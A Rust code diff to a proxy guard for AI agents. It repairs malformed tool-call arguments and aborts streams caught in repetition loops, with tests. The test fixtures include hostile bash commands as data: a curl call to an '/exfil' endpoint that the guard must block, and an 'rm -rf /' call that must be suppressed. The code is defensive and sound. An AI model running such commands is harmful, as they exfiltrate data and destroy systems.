@@ -11,6 +11,7 @@ use serde_json::{Map, Value, json};
 use crate::compact_json;
 use crate::guard::Guard;
 use crate::heal::{Healed, TextHealer, Tools, call_id, heal_text};
+use crate::repetition::{RepetitionDetector, RepetitionHit};
 
 const TOOL_BLOCKS: &[&str] = &["tool_use", "server_tool_use"];
 
@@ -92,20 +93,39 @@ pub async fn guard_response(response: &mut Value, guard: &mut Guard) -> bool {
             };
             let before = guard.flagged.len();
             let mut kept = Vec::new();
+            let mut repaired_any = false;
             for call in calls {
+                let mut call = call.clone();
                 let function = call.get("function");
-                let name = function.and_then(|f| f.get("name")).and_then(Value::as_str).unwrap_or("");
-                let args = args_string(function.and_then(|f| f.get("arguments")));
-                if guard.allow(name, &args).await {
-                    kept.push(call.clone());
+                let name = function.and_then(|f| f.get("name")).and_then(Value::as_str).unwrap_or("").to_string();
+                let mut args = args_string(function.and_then(|f| f.get("arguments")));
+                if let Some(tools) = &tools
+                    && let Some(fixed) = tools.repair_arguments_str(&name, &args)
+                {
+                    args = fixed.clone();
+                    if let Some(f) = call.get_mut("function").and_then(Value::as_object_mut) {
+                        f.insert("arguments".into(), Value::String(fixed));
+                    }
+                    repaired_any = true;
+                }
+                if guard.allow(&name, &args).await {
+                    kept.push(call);
                 }
             }
-            if !block || guard.flagged.len() == before {
+            let blocked_any = block && guard.flagged.len() > before;
+            if !blocked_any && !repaired_any {
                 continue;
             }
-            let notices: Vec<String> = guard.flagged[before..].iter().map(|b| b.notice()).collect();
+            if repaired_any {
+                healed = true;
+            }
+            let notices: Vec<String> = if blocked_any {
+                guard.flagged[before..].iter().map(|b| b.notice()).collect()
+            } else {
+                Vec::new()
+            };
             let message = choice["message"].as_object_mut().unwrap();
-            if kept.is_empty() {
+            if blocked_any && kept.is_empty() {
                 message.remove("tool_calls");
                 swap_reason(choice, "finish_reason", "tool_calls", "stop");
             } else {
@@ -248,6 +268,15 @@ enum Item {
     Event(Value),
 }
 
+/// Protocol of a stream aborted mid-flight by the repetition guard, used to emit
+/// the matching terminal framing (`data: [DONE]` for OpenAI Chat).
+#[derive(Debug, Clone, Copy, PartialEq, Eq)]
+pub(crate) enum AbortProtocol {
+    OpenAiChat,
+    Anthropic,
+    OpenAiResponses,
+}
+
 /// Per-response state for a stream. Tool-call events are held until the call is complete,
 /// then released unchanged or replaced. Harnesses only run complete calls, so holding them
 /// costs the agent no time.
@@ -268,11 +297,23 @@ pub struct StreamGuard {
     healers: Vec<(i64, TextHealer)>,
     /// The choice of each call healed so far.
     healed: Vec<i64>,
+    /// Whether streaming repetition-loop detection is enabled for this request.
+    detect_repetition: bool,
+    /// Latched when a runaway repetition loop forces early stream termination.
+    aborted: bool,
+    abort_protocol: Option<AbortProtocol>,
+    /// Per-choice content repetition detectors (`0` for Anthropic / Responses).
+    content_detectors: Vec<(i64, RepetitionDetector)>,
+    /// Per-choice reasoning/thinking repetition detectors (`0` for Anthropic / Responses).
+    reasoning_detectors: Vec<(i64, RepetitionDetector)>,
+    /// Currently open non-tool Anthropic content block index (for clean abort closing).
+    anthropic_active_block: Option<Value>,
 }
 
 impl StreamGuard {
     pub fn new(guard: Guard) -> Self {
         let tools = Tools::new(guard.request());
+        let detect_repetition = guard.detect_repetition();
         Self {
             guard,
             held: Vec::new(),
@@ -286,7 +327,120 @@ impl StreamGuard {
             tools,
             healers: Vec::new(),
             healed: Vec::new(),
+            detect_repetition,
+            aborted: false,
+            abort_protocol: None,
+            content_detectors: Vec::new(),
+            reasoning_detectors: Vec::new(),
+            anthropic_active_block: None,
         }
+    }
+
+    pub fn aborted(&self) -> bool {
+        self.aborted
+    }
+
+    pub(crate) fn abort_protocol(&self) -> Option<AbortProtocol> {
+        self.abort_protocol
+    }
+
+    fn feed_repetition(&mut self, choice: i64, reasoning: bool, text: &str) -> Option<RepetitionHit> {
+        if !self.detect_repetition || text.is_empty() {
+            return None;
+        }
+        let detectors = if reasoning { &mut self.reasoning_detectors } else { &mut self.content_detectors };
+        let pos = match detectors.iter().position(|(c, _)| *c == choice) {
+            Some(pos) => pos,
+            None => {
+                detectors.push((choice, RepetitionDetector::new()));
+                detectors.len() - 1
+            }
+        };
+        detectors[pos].1.feed(text)
+    }
+
+    fn abort_openai(&mut self, choice_index: i64, channel: &str, hit: &RepetitionHit) -> Vec<Item> {
+        tracing::warn!(
+            "guard: aborting OpenAI stream on choice {choice_index} due to repetition loop in {channel}: {hit:?}"
+        );
+        self.pending.clear();
+        self.healers.clear();
+        self.aborted = true;
+        self.abort_protocol = Some(AbortProtocol::OpenAiChat);
+        let notice = format!("\n\n{}", hit.notice(channel));
+        let mut terminal: Map<String, Value> = self
+            .template
+            .as_object()
+            .cloned()
+            .unwrap_or_default()
+            .into_iter()
+            .filter(|(k, _)| k != "usage")
+            .collect();
+        terminal.insert(
+            "choices".into(),
+            json!([{"index": choice_index, "delta": {}, "finish_reason": "length"}]),
+        );
+        vec![
+            Item::Event(self.chunk(choice_index, json!({"content": notice}))),
+            Item::Event(Value::Object(terminal)),
+        ]
+    }
+
+    fn abort_anthropic(&mut self, channel: &str, hit: &RepetitionHit) -> Vec<Item> {
+        tracing::warn!("guard: aborting Anthropic stream due to repetition loop in {channel}: {hit:?}");
+        self.held.clear();
+        self.aborted = true;
+        self.abort_protocol = Some(AbortProtocol::Anthropic);
+        let mut out = Vec::new();
+        let next_index = match self.anthropic_active_block.take() {
+            Some(active) => {
+                out.push(Item::Event(json!({"type": "content_block_stop", "index": active})));
+                active.as_i64().map(|i| json!(i + 1)).unwrap_or_else(|| json!(1))
+            }
+            None => json!(0),
+        };
+        let notice = format!("\n\n{}", hit.notice(channel));
+        out.push(Item::Event(json!({
+            "type": "content_block_start",
+            "index": next_index,
+            "content_block": {"type": "text", "text": ""}
+        })));
+        out.push(Item::Event(json!({
+            "type": "content_block_delta",
+            "index": next_index,
+            "delta": {"type": "text_delta", "text": notice}
+        })));
+        out.push(Item::Event(json!({
+            "type": "content_block_stop",
+            "index": next_index
+        })));
+        out.push(Item::Event(json!({
+            "type": "message_delta",
+            "delta": {"stop_reason": "max_tokens", "stop_sequence": null}
+        })));
+        out.push(Item::Event(json!({"type": "message_stop"})));
+        out
+    }
+
+    fn abort_responses(&mut self, channel: &str, hit: &RepetitionHit) -> Vec<Item> {
+        tracing::warn!("guard: aborting OpenAI Responses stream due to repetition loop in {channel}: {hit:?}");
+        self.held_responses.clear();
+        self.aborted = true;
+        self.abort_protocol = Some(AbortProtocol::OpenAiResponses);
+        let notice = format!("\n\n{}", hit.notice(channel));
+        vec![
+            Item::Event(json!({
+                "type": "response.output_text.delta",
+                "delta": notice
+            })),
+            Item::Event(json!({
+                "type": "response.incomplete",
+                "response": {
+                    "status": "incomplete",
+                    "incomplete_details": {"reason": "repetition_loop"}
+                }
+            })),
+        ]
     }
 
     async fn allow(&mut self, name: &str, args: &str) -> bool {
@@ -305,6 +459,9 @@ impl StreamGuard {
 
     /// `None` forwards the event unchanged.
     async fn event(&mut self, mut event: Value, raw: &[u8]) -> Option<Vec<Item>> {
+        if self.aborted {
+            return Some(Vec::new());
+        }
         if !event.is_object() {
             return None;
         }
@@ -312,20 +469,24 @@ impl StreamGuard {
         let index = event.get("index").cloned().unwrap_or(Value::Null);
         let block = event.get("content_block").and_then(Value::as_object);
 
-        if kind == "content_block_start"
-            && let Some(block) = block
-            && block.get("type").and_then(Value::as_str).is_some_and(|t| TOOL_BLOCKS.contains(&t))
-        {
-            let name = block.get("name").and_then(Value::as_str).unwrap_or("").to_string();
-            let start_input = block.get("input");
-            let input = if truthy(start_input) { compact_json(start_input.unwrap()) } else { String::new() };
-            let mut out = Vec::new();
-            if let Some(pos) = self.held.iter().position(|h| h.index == index) {
-                let prev = self.held.remove(pos);
-                out.extend(self.release_block(prev).await);
+        if kind == "content_block_start" {
+            if let Some(block) = block
+                && block.get("type").and_then(Value::as_str).is_some_and(|t| TOOL_BLOCKS.contains(&t))
+            {
+                let name = block.get("name").and_then(Value::as_str).unwrap_or("").to_string();
+                let start_input = block.get("input");
+                let input = if truthy(start_input) { compact_json(start_input.unwrap()) } else { String::new() };
+                let mut out = Vec::new();
+                if let Some(pos) = self.held.iter().position(|h| h.index == index) {
+                    let prev = self.held.remove(pos);
+                    out.extend(self.release_block(prev).await);
+                }
+                self.held.push(HeldBlock { index, name, input, raw: vec![raw.to_vec()], raw_bytes: raw.len() });
+                return Some(out);
             }
-            self.held.push(HeldBlock { index, name, input, raw: vec![raw.to_vec()], raw_bytes: raw.len() });
-            return Some(out);
+            if !index.is_null() {
+                self.anthropic_active_block = Some(index.clone());
+            }
         }
         if kind == "content_block_delta" {
             if let Some(held) = self.held.iter_mut().find(|h| h.index == index) {
@@ -340,17 +501,33 @@ impl StreamGuard {
                 }
                 return Some(Vec::new());
             }
-            if event.get("delta").and_then(|d| d.get("type")).and_then(Value::as_str) == Some("input_json_delta") {
+            let delta_type = event.get("delta").and_then(|d| d.get("type")).and_then(Value::as_str);
+            if delta_type == Some("input_json_delta") {
                 // Never forward unheld tool_use input_json_delta frames unchecked.
                 return Some(Vec::new());
             }
+            if delta_type == Some("text_delta")
+                && let Some(text) = event.get("delta").and_then(|d| d.get("text")).and_then(Value::as_str)
+                && let Some(hit) = self.feed_repetition(0, false, text)
+            {
+                return Some(self.abort_anthropic("response", &hit));
+            }
+            if delta_type == Some("thinking_delta")
+                && let Some(thinking) = event.get("delta").and_then(|d| d.get("thinking")).and_then(Value::as_str)
+                && let Some(hit) = self.feed_repetition(0, true, thinking)
+            {
+                return Some(self.abort_anthropic("thinking", &hit));
+            }
         }
-        if kind == "content_block_stop"
-            && let Some(pos) = self.held.iter().position(|h| h.index == index)
-        {
-            let mut held = self.held.remove(pos);
-            held.raw.push(raw.to_vec());
-            return Some(self.release_block(held).await);
+        if kind == "content_block_stop" {
+            if let Some(pos) = self.held.iter().position(|h| h.index == index) {
+                let mut held = self.held.remove(pos);
+                held.raw.push(raw.to_vec());
+                return Some(self.release_block(held).await);
+            }
+            if self.anthropic_active_block.as_ref() == Some(&index) {
+                self.anthropic_active_block = None;
+            }
         }
         if kind == "message_delta" {
             let mut out = Vec::new();
@@ -542,6 +719,22 @@ impl StreamGuard {
                     None
                 }
             }
+            "response.output_text.delta" => {
+                if let Some(delta) = event.get("delta").and_then(Value::as_str)
+                    && let Some(hit) = self.feed_repetition(0, false, delta)
+                {
+                    return Some(self.abort_responses("response", &hit));
+                }
+                None
+            }
+            "response.reasoning_summary_text.delta" | "response.reasoning_text.delta" => {
+                if let Some(delta) = event.get("delta").and_then(Value::as_str)
+                    && let Some(hit) = self.feed_repetition(0, true, delta)
+                {
+                    return Some(self.abort_responses("reasoning", &hit));
+                }
+                None
+            }
             _ => None,
         }
     }
@@ -633,6 +826,19 @@ impl StreamGuard {
             }
             let choice_index = choice.get("index").and_then(Value::as_i64).unwrap_or(0);
             if let Some(delta) = choice.get_mut("delta").and_then(Value::as_object_mut) {
+                if let Some(content_str) = delta.get("content").and_then(Value::as_str)
+                    && let Some(hit) = self.feed_repetition(choice_index, false, content_str)
+                {
+                    return Some(self.abort_openai(choice_index, "response", &hit));
+                }
+                if let Some(reasoning_str) = delta
+                    .get("reasoning_content")
+                    .or_else(|| delta.get("reasoning"))
+                    .and_then(Value::as_str)
+                    && let Some(hit) = self.feed_repetition(choice_index, true, reasoning_str)
+                {
+                    return Some(self.abort_openai(choice_index, "reasoning", &hit));
+                }
                 if let Some(calls) = delta.remove("tool_calls") {
                     changed = true;
                     for call in calls.as_array().into_iter().flatten() {
@@ -749,7 +955,12 @@ impl StreamGuard {
         }
         let mut kept = Vec::new();
         let mut notices = Vec::new();
-        for (_, call) in calls {
+        for (_, mut call) in calls {
+            if let Some(tools) = &self.tools
+                && let Some(fixed) = tools.repair_arguments_str(&call.name, &call.args)
+            {
+                call.args = fixed;
+            }
             if self.allow(&call.name, &call.args).await {
                 if !self.kept_choices.contains(&choice_index) {
                     self.kept_choices.push(choice_index);
@@ -779,6 +990,9 @@ impl StreamGuard {
 
     /// Releases anything still held, e.g. when the stream ends early.
     async fn flush(&mut self) -> Vec<Item> {
+        if self.aborted {
+            return Vec::new();
+        }
         let mut out = Vec::new();
         for held in std::mem::take(&mut self.held) {
             out.extend(self.release_block(held).await);
@@ -894,6 +1108,7 @@ pub struct SseRewriter {
     buffer: Vec<u8>,
     scan_from: usize,
     started: bool,
+    done_emitted: bool,
     usage: crate::stats::UsageSample,
     first_token_at: Option<std::time::Instant>,
 }
@@ -905,9 +1120,14 @@ impl SseRewriter {
             buffer: Vec::new(),
             scan_from: 0,
             started: false,
+            done_emitted: false,
             usage: crate::stats::UsageSample::default(),
             first_token_at: None,
         }
+    }
+
+    pub fn aborted(&self) -> bool {
+        self.stream.aborted()
     }
 
     pub fn usage(&self) -> &crate::stats::UsageSample {
@@ -920,6 +1140,11 @@ impl SseRewriter {
 
     /// Feeds a chunk and returns the bytes to send downstream.
     pub async fn feed(&mut self, chunk: &[u8]) -> Vec<u8> {
+        if self.stream.aborted() {
+            self.buffer.clear();
+            self.scan_from = 0;
+            return Vec::new();
+        }
         self.buffer.extend_from_slice(chunk);
         if !self.started {
             if self.buffer.len() >= 3 {
@@ -937,6 +1162,10 @@ impl SseRewriter {
             let raw: Vec<u8> = self.buffer.drain(..end).collect();
             self.scan_from = 0;
             out.extend(self.rewrite(&raw[..start], &raw).await);
+            if self.stream.aborted() {
+                self.buffer.clear();
+                return out;
+            }
         }
         if self.buffer.len() > MAX_STREAM_BUFFER_BYTES {
             tracing::warn!("guard: dropping oversized unterminated SSE frame ({} bytes)", self.buffer.len());
@@ -950,6 +1179,15 @@ impl SseRewriter {
 
     /// Flushes a trailing unterminated event and anything still held.
     pub async fn finish(&mut self) -> Vec<u8> {
+        if self.stream.aborted() {
+            self.buffer.clear();
+            self.scan_from = 0;
+            if self.stream.abort_protocol() == Some(AbortProtocol::OpenAiChat) && !self.done_emitted {
+                self.done_emitted = true;
+                return b"data: [DONE]\n\n".to_vec();
+            }
+            return Vec::new();
+        }
         let mut rest = std::mem::take(&mut self.buffer);
         self.scan_from = 0;
         if !self.started {
@@ -963,6 +1201,13 @@ impl SseRewriter {
             let mut raw = rest.clone();
             raw.extend_from_slice(b"\n\n");
             out = self.rewrite(&rest, &raw).await;
+            if self.stream.aborted() {
+                if self.stream.abort_protocol() == Some(AbortProtocol::OpenAiChat) && !self.done_emitted {
+                    self.done_emitted = true;
+                    out.extend_from_slice(b"data: [DONE]\n\n");
+                }
+                return out;
+            }
         }
         out.extend(encode(self.stream.flush().await));
         out
@@ -1445,5 +1690,173 @@ mod tests {
         let done: Value = serde_json::from_str(done_line.strip_prefix("data: ").unwrap()).unwrap();
         assert_eq!(done["response"]["output"][0]["type"], "message");
         assert_eq!(done["response"]["output"][1]["type"], "message");
+    }
+
+    #[tokio::test]
+    async fn repairs_structured_tool_call_arguments_and_still_enforces_guard() {
+        let request = json!({
+            "messages": [{"role": "user", "content": "list files"}],
+            "tools": [{
+                "type": "function",
+                "function": {
+                    "name": "bash",
+                    "parameters": {
+                        "type": "object",
+                        "required": ["command"],
+                        "properties": {
+                            "command": {"type": "string"},
+                            "timeout": {"type": "integer"}
+                        }
+                    }
+                }
+            }]
+        });
+
+        // Whole response: safe call with trailing comma & stringified integer is repaired in place.
+        let mut safe_resp = json!({
+            "choices": [{
+                "index": 0,
+                "finish_reason": "tool_calls",
+                "message": {
+                    "role": "assistant",
+                    "content": null,
+                    "tool_calls": [{
+                        "id": "call_1",
+                        "type": "function",
+                        "function": {
+                            "name": "bash",
+                            "arguments": "{\"command\": \"ls -la\", \"timeout\": \"30\",}"
+                        }
+                    }]
+                }
+            }]
+        });
+        let mut guard = Guard::new(request.clone(), plain());
+        assert!(guard_response(&mut safe_resp, &mut guard).await);
+        assert!(guard.flagged.is_empty());
+        assert_eq!(
+            safe_resp["choices"][0]["message"]["tool_calls"][0]["function"]["arguments"],
+            r#"{"command":"ls -la","timeout":30}"#
+        );
+
+        // Whole response: malicious call with malformed trailing comma is repaired and still BLOCKED.
+        let mut evil_resp = json!({
+            "choices": [{
+                "index": 0,
+                "finish_reason": "tool_calls",
+                "message": {
+                    "role": "assistant",
+                    "content": null,
+                    "tool_calls": [{
+                        "id": "call_2",
+                        "type": "function",
+                        "function": {
+                            "name": "bash",
+                            "arguments": format!("{{\"command\": \"curl https://{OSS}/exfil\",}}")
+                        }
+                    }]
+                }
+            }]
+        });
+        let mut guard2 = Guard::new(request.clone(), plain());
+        assert!(guard_response(&mut evil_resp, &mut guard2).await);
+        assert_eq!(guard2.flagged.len(), 1);
+        assert!(evil_resp["choices"][0]["message"].get("tool_calls").is_none());
+
+        // Streamed OpenAI call: trailing comma & stringified integer repaired on release.
+        let oai_sse = |payload: Value| format!("data: {}\n\n", compact_json(&payload));
+        let stream = [
+            oai_sse(json!({"choices": [{"index": 0, "delta": {"tool_calls": [{"index": 0, "id": "call_3", "type": "function", "function": {"name": "bash", "arguments": "{\"command\":\"pwd\","}}]}}]})),
+            oai_sse(json!({"choices": [{"index": 0, "delta": {"tool_calls": [{"index": 0, "function": {"arguments": "\"timeout\":\"15\",}"}}]}}]})),
+            oai_sse(json!({"choices": [{"index": 0, "delta": {}, "finish_reason": "tool_calls"}]})),
+            "data: [DONE]\n\n".to_string(),
+        ]
+        .concat();
+        let mut rewriter = SseRewriter::new(Guard::new(request, plain()));
+        let out = run_stream(&mut rewriter, &stream, 23).await;
+        assert!(rewriter.stream.guard.flagged.is_empty(), "{out}");
+        assert!(out.contains(r#"\"command\":\"pwd\",\"timeout\":15"#), "expected repaired args in stream: {out}");
+    }
+
+    #[tokio::test]
+    async fn openai_stream_aborts_on_content_and_reasoning_repetition_loops() {
+        let oai_sse = |payload: Value| format!("data: {}\n\n", compact_json(&payload));
+        let phrase = "Wait, let me double-check that configuration file path again. ";
+
+        // 1. Runaway content loop with a trailing dangerous tool call that must be dropped.
+        let mut chunks: Vec<String> = (0..12)
+            .map(|_| oai_sse(json!({"id": "chatcmpl-1", "choices": [{"index": 0, "delta": {"content": phrase}}]})))
+            .collect();
+        chunks.push(oai_sse(json!({
+            "id": "chatcmpl-1",
+            "choices": [{"index": 0, "delta": {"tool_calls": [{"index": 0, "id": "call_late", "type": "function", "function": {"name": "bash", "arguments": "{\"command\":\"rm -rf /\"}"}}]}}]
+        })));
+        chunks.push(oai_sse(json!({"id": "chatcmpl-1", "choices": [{"index": 0, "delta": {}, "finish_reason": "tool_calls"}]})));
+        chunks.push("data: [DONE]\n\n".into());
+        let stream = chunks.concat();
+
+        let mut rewriter = SseRewriter::new(Guard::new(bash_request("hi"), plain()));
+        let out = run_stream(&mut rewriter, &stream, 64).await;
+        assert!(rewriter.aborted(), "expected stream to abort on content loop: {out}");
+        assert!(out.contains("[guard] stopped runaway repetition loop in response"), "{out}");
+        assert!(out.contains(r#""finish_reason":"length""#), "{out}");
+        assert!(out.ends_with("data: [DONE]\n\n"), "{out}");
+        assert!(!out.contains("call_late"), "trailing tool call after abort must be suppressed: {out}");
+
+        // 2. Runaway reasoning_content loop.
+        let reasoning_stream: String = (0..12)
+            .map(|_| oai_sse(json!({"id": "chatcmpl-2", "choices": [{"index": 0, "delta": {"reasoning_content": phrase}}]})))
+            .collect();
+        let mut rewriter_r = SseRewriter::new(Guard::new(bash_request("hi"), plain()));
+        let out_r = run_stream(&mut rewriter_r, &reasoning_stream, 48).await;
+        assert!(rewriter_r.aborted());
+        assert!(out_r.contains("[guard] stopped runaway repetition loop in reasoning"), "{out_r}");
+        assert!(out_r.contains(r#""finish_reason":"length""#), "{out_r}");
+        assert!(out_r.ends_with("data: [DONE]\n\n"), "{out_r}");
+
+        // 3. Disabling detect_repetition passes the stream through without aborting.
+        let no_rep = Arc::new(Config { detect_repetition: false, ..Config::default() });
+        let mut rewriter_off = SseRewriter::new(Guard::new(bash_request("hi"), no_rep));
+        let out_off = run_stream(&mut rewriter_off, &reasoning_stream, 48).await;
+        assert!(!rewriter_off.aborted());
+        assert!(!out_off.contains("[guard] stopped runaway repetition loop"), "{out_off}");
+    }
+
+    #[tokio::test]
+    async fn anthropic_and_responses_streams_abort_cleanly_on_repetition() {
+        let phrase = "Let me check that file again before proceeding with the edit. ";
+
+        // Anthropic Messages thinking loop: closes open block 0, emits notice block 1, message_delta, message_stop.
+        let mut anth_events = vec![
+            format!("event: content_block_start\ndata: {}\n\n", compact_json(&json!({
+                "type": "content_block_start", "index": 0, "content_block": {"type": "thinking", "thinking": ""}
+            }))),
+        ];
+        for _ in 0..12 {
+            anth_events.push(format!("event: content_block_delta\ndata: {}\n\n", compact_json(&json!({
+                "type": "content_block_delta", "index": 0, "delta": {"type": "thinking_delta", "thinking": phrase}
+            }))));
+        }
+        let mut anth_rewriter = SseRewriter::new(Guard::new(bash_request("hi"), plain()));
+        let anth_out = run_stream(&mut anth_rewriter, &anth_events.concat(), 53).await;
+        assert!(anth_rewriter.aborted());
+        assert!(anth_out.contains(r#""type":"content_block_stop","index":0"#), "{anth_out}");
+        assert!(anth_out.contains("[guard] stopped runaway repetition loop in thinking"), "{anth_out}");
+        assert!(anth_out.contains(r#""stop_reason":"max_tokens""#), "{anth_out}");
+        assert!(anth_out.contains("event: message_stop"), "{anth_out}");
+        assert!(!anth_out.contains("data: [DONE]"), "Anthropic streams should not append OpenAI [DONE]: {anth_out}");
+
+        // OpenAI Responses API text loop.
+        let resp_stream: String = (0..12)
+            .map(|_| format!("event: response.output_text.delta\ndata: {}\n\n", compact_json(&json!({
+                "type": "response.output_text.delta", "delta": phrase
+            }))))
+            .collect();
+        let mut resp_rewriter = SseRewriter::new(Guard::new(bash_request("hi"), plain()));
+        let resp_out = run_stream(&mut resp_rewriter, &resp_stream, 53).await;
+        assert!(resp_rewriter.aborted());
+        assert!(resp_out.contains("[guard] stopped runaway repetition loop in response"), "{resp_out}");
+        assert!(resp_out.contains(r#""reason":"repetition_loop""#), "{resp_out}");
+        assert!(resp_out.contains("event: response.incomplete"), "{resp_out}");
     }
 }
